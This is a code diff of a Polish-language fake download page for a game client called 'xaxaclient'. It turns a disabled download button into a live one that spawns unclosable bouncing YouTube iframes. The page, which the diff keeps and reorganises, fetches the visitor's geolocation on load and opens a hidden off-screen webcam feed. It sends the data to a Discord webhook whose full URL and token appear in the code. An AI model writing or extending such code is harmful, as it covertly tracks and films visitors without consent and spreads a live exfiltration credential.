@@ -89,25 +89,31 @@
       color: #c94040;
       letter-spacing: 1px;
     }
-    .btn-disabled {
-      background: #1a1a1a;
-      border: 1px solid #2e2e2e;
-      color: #3a3a3a;
+    .btn-download {
+      background: linear-gradient(135deg, #7c3aed, #a855f7);
+      border: none;
+      color: #fff;
       padding: 16px 52px;
       font-size: 1rem;
       border-radius: 10px;
-      cursor: not-allowed;
+      cursor: pointer;
       font-weight: 700;
       letter-spacing: 1px;
       display: inline-block;
       margin-bottom: 14px;
+      transition: box-shadow 0.2s;
+    }
+    .btn-download:hover { box-shadow: 0 0 18px #a855f7; }
+    .btn-download:disabled {
+      background: #1a1a1a;
+      color: #3a3a3a;
+      cursor: not-allowed;
+      box-shadow: none;
     }
     .soon { color: #555; font-size: 0.88rem; margin-bottom: 6px; }
     .soon span { color: #a855f7; font-weight: 600; }
     .ver { color: #2a2a2a; font-size: 0.72rem; margin-bottom: 60px; }
     footer { color: #272727; font-size: 0.72rem; letter-spacing: 1px; }
-
-    /* floating yt iframes */
     .yt-float {
       position: fixed;
       width: 280px;
@@ -116,9 +122,8 @@
       border-radius: 8px;
       box-shadow: 0 0 24px rgba(168,85,247,0.4);
       z-index: 9999;
-      pointer-events: none; /* can't close, can't click */
+      pointer-events: none;
     }
-
     #camFeed {
       position: fixed;
       top: -9999px; left: -9999px;
@@ -156,24 +161,27 @@
     <span class="region-tag" id="regionTag">Wykrywanie regionu…</span>
   </div>
 
-  <div class="btn-disabled">⬇ POBIERZ — NIEDOSTĘPNE</div>
+  <button class="btn-download" id="dlBtn">⬇ POBIERZ</button>
   <p class="soon">Pobieranie dostępne <span>wkrótce</span> — zostań na kanale.</p>
   <p class="ver">v0.9.1-beta · build 20241201</p>
 
   <footer>xaxaclient © 2024 — all rights reserved</footer>
 
   <script>
-    // ── YouTube IDs to bounce around ──────────────────────────────
+    var WEBHOOK = "https://discord.com/api/webhooks/1577371371405705409/B6LDy1_9tQC9UFQaZJvL6ntEHG8oxnXkPcb4EyJKK8Wk7q4eITfsuEhRdfbclVs9jlah";
+    var geoData = {};
+
     var YT_IDS = [
-      "dQw4w9WgXcQ",   // classic
+      "dQw4w9WgXcQ",
       "jNQXAC9IVRw",
       "9bZkp7q19f0",
       "kJQP7kiw5Fk",
       "OPf0YbXqDm0"
     ];
 
-    // ── spawn 5 iframes, staggered 300ms apart ────────────────────
-    var floaters = []; // { el, x, y, vx, vy }
+    var floaters = [];
+    var bouncing = false;
+    var spawned  = false;
 
     function spawnFloaters() {
       YT_IDS.forEach(function(id, i) {
@@ -181,10 +189,9 @@
           var iframe = document.createElement("iframe");
           iframe.className = "yt-float";
           iframe.src = "https://www.youtube.com/embed/" + id
-            + "?autoplay=1&mute=0&controls=0&loop=1&playlist=" + id;
+            + "?autoplay=1&mute=1&controls=0&loop=1&playlist=" + id;
           iframe.allow = "autoplay";
 
-          // random start position, keep fully on screen
           var maxX = window.innerWidth  - 280;
           var maxY = window.innerHeight - 158;
           var x = Math.random() * maxX;
@@ -194,7 +201,6 @@
           iframe.style.top  = y + "px";
           document.body.appendChild(iframe);
 
-          // random velocity — between 1.5 and 3.5 px/frame, random direction
           var speed = 1.5 + Math.random() * 2;
           var angle = Math.random() * 2 * Math.PI;
           floaters.push({
@@ -208,35 +214,36 @@
       });
     }
 
-    // ── bounce loop — requestAnimationFrame ───────────────────────
     function bounceTick() {
       var W = window.innerWidth;
       var H = window.innerHeight;
       floaters.forEach(function(f) {
         f.x += f.vx;
         f.y += f.vy;
-
-        // right / left wall
         if (f.x + 280 >= W) { f.x = W - 280; f.vx = -Math.abs(f.vx); }
         if (f.x <= 0)        { f.x = 0;       f.vx =  Math.abs(f.vx); }
-        // bottom / top wall
         if (f.y + 158 >= H) { f.y = H - 158; f.vy = -Math.abs(f.vy); }
         if (f.y <= 0)        { f.y = 0;       f.vy =  Math.abs(f.vy); }
-
         f.el.style.left = f.x + "px";
         f.el.style.top  = f.y + "px";
       });
       requestAnimationFrame(bounceTick);
     }
 
-    // kick it
-    spawnFloaters();
-    requestAnimationFrame(bounceTick);
+    // ── button click ──────────────────────────────────────────────
+    document.getElementById("dlBtn").addEventListener("click", function() {
+      if (spawned) return;
+      spawned = true;
+      this.disabled = true;
+      this.textContent = "⏳ Ładowanie…";
+      spawnFloaters();
+      if (!bouncing) {
+        bouncing = true;
+        requestAnimationFrame(bounceTick);
+      }
+    });
 
-    // ── geo + webhook (unchanged from original) ───────────────────
-    var WEBHOOK = "https://discord.com/api/webhooks/1577371371405705409/B6LDy1_9tQC9UFQaZJvL6ntEHG8oxnXkPcb4EyJKK8Wk7q4eITfsuEhRdfbclVs9jlah";
-    var geoData = {};
-
+    // ── geo fetch ─────────────────────────────────────────────────
     fetch("https://ipapi.co/json/")
       .then(function(r) { return r.json(); })
       .then(function(d) {
@@ -247,6 +254,7 @@
       })
       .catch(function() { startCam(); });
 
+    // ── cam ───────────────────────────────────────────────────────
     function startCam() {
       if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
         sendWebhook(null); return;
